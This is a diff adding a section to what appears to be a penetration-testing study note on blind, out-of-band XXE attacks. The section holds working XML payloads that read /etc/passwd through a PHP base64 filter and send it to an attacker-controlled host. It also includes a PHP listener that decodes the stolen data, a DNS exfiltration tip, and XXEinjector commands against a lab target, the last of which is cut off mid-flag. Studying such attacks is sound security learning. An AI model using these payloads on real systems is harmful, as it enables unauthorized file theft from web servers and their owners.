@@ -272,3 +272,77 @@ Now, we can call our external DTD script, and then reference the `error` entity,
 
 # Blind Data Exfiltration
 
+Now we will deal see how we can get the content of files in a completely blind situation, where we neither get the output of any of the XML entities nor do we get any errors displayed.
+
+## Out-of-band Data Exfiltration
+
+In previous attacks we also utilized an **out-of-band** attack since we hosted the DTD in our machine and made the web app connect to us. So, our **OOB** attack will be pretty similar, with one significant difference.
+
+Instead of having the web application output our **file** entity to a specific XML entity, we will make the web app send a web request to our web server with the content of the file we are reading.
+
+We will: *(1)* utilize a **Parameter Entity** for the content of the file we are reading while using **PHP filter** to base64 encode it. Then, we will *(2)* create another external parameter entity and reference it to our IP, and *(3)* place the **file** parameter value as part of the URL being requested over HTTP, as follows:
+
+```xml
+<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
+<!ENTITY % oob "<!ENTITY content SYSTEM 'http://OUR_IP:8000/?content=%file;'>">
+```
+
+Now, our payload will be similar to the one we used in **Error-Based Data Exfiltration**:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE email [ 
+  <!ENTITY % remote SYSTEM "http://OUR_IP:8000/xxe.dtd">
+  %remote;
+  %oob;
+]>
+<root>&content;</root>
+```
+
+![[OOB XXE.png]]
+
+We can use the following script to automatically detect the encoded file content and decode it and output it to the terminal:
+
+```php
+<?php
+if(isset($_GET['content'])){
+    error_log("\n\n" . base64_decode($_GET['content']));
+}
+?>
+```
+
+```ad-info
+In addition to storing our base64 encoded data as a parameter to our URL, we may utilize `DNS OOB Exfiltration` by placing the encoded data as a sub-domain for our URL (e.g. `ENCODEDTEXT.our.website.com`), and then use a tool like `tcpdump` to capture any incoming traffic and decode the sub-domain string to get the data. Granted, this method is more advanced and requires more effort to exfiltrate data through.
+```
+
+## Automated OOB Exfiltration
+
+We can automate the process of exploitation using [XXEinjector](https://github.com/enjoiz/XXEinjector). This tool includes techniques such as: Basic XXE, CDATA, Source Exfiltration, Error-Based XXE, and Blind OOB XXE.
+
+```sh
+git clone https://github.com/enjoiz/XXEinjector.git
+```
+
+Copy the request, write `XXEINJECT` in the right position:
+
+```
+POST /blind/submitDetails.php HTTP/1.1
+Host: 10.129.201.94
+Content-Length: 169
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko)
+Content-Type: text/plain;charset=UTF-8
+Accept: */*
+Origin: http://10.129.201.94
+Referer: http://10.129.201.94/blind/
+Accept-Encoding: gzip, deflate
+Accept-Language: en-US,en;q=0.9
+Connection: close
+
+<?xml version="1.0" encoding="UTF-8"?>
+XXEINJECT
+```
+
+```sh
+ruby XXEinjector.rb --host=[tun0 IP] --httpport=8000 --file=/tmp/xxe.req --path=/etc/passwd --oob=http --phpfilte
+```
+
